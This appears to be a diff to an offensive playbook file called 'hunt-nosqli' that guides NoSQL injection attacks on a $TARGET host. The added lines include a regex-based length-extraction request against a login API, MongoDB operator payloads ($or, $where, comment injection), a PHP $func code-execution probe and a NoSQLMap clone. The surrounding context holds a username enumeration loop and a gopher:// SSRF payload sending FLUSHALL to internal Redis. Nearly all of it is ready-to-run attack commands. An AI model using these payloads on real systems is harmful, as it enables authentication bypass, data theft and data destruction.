@@ -1,7 +1,7 @@
 ---
 name: hunt-nosqli
 description: Hunt NoSQL Injection — MongoDB operator injection ($where, $regex, $gt, $ne), CouchDB, Redis command injection, auth bypass via NoSQLi, data dump. Use when target uses MongoDB/Mongoose, CouchDB, Redis, or shows NoSQL error messages.
-sources: hackerone_public
+sources: hackerone_public, github
 ---
 
 # HUNT-NOSQLI — NoSQL Injection
@@ -93,6 +93,11 @@ curl -s -X POST https://$TARGET/api/search \
 
 ### Phase 4 — Data Dump via Regex
 ```bash
+# Extract length information first
+curl -s "https://$TARGET/api/login" \
+  --data "username[$ne]=toto&password[$regex]=.{1}"
+# Change .{1} to .{2}, .{3} etc. — when response changes, you found the length
+
 # Enumerate usernames character by character
 for c in a b c d e f g h i j k l m n o p q r s t u v w x y z; do
   RESP=$(curl -s -X POST https://$TARGET/api/users \
@@ -110,9 +115,32 @@ nosqlmap -u "https://$TARGET/api/login" --attack 1
 
 # nosqlmap data extraction
 nosqlmap -u "https://$TARGET/api/login" --attack 2
+
+# NoSQLMap (original tool)
+git clone https://github.com/codingo/NoSQLMap
+python3 NoSQLMap.py
 ```
 
-### Phase 6 — Redis via SSRF
+### Phase 6 — PHP $func Arbitrary Execution (MongoDB)
+If the app uses the legacy MongoDB PHP driver, test `$func`:
+```json
+{"username": "admin", "$func": "var_dump"}
+```
+When `$func` is supported, arbitrary PHP functions can be called on the database server.
+
+### Additional MongoDB Injection Payloads
+```json
+// $or injection
+{ "$or": [ {}, { "a":"a" } ] }
+
+// $where direct
+{ "$where": "1 == 1" }
+
+// Comment injection
+{ "username": "admin', $or: [ {}, { 'a':'a } ], $comment: 'successful injection" }
+```
+
+### Phase 7 — Redis via SSRF
 ```bash
 # If SSRF found, probe internal Redis via gopher://
 curl "https://$TARGET/fetch?url=gopher://127.0.0.1:6379/_*1%0d%0a%248%0d%0aflushall%0d%0a"
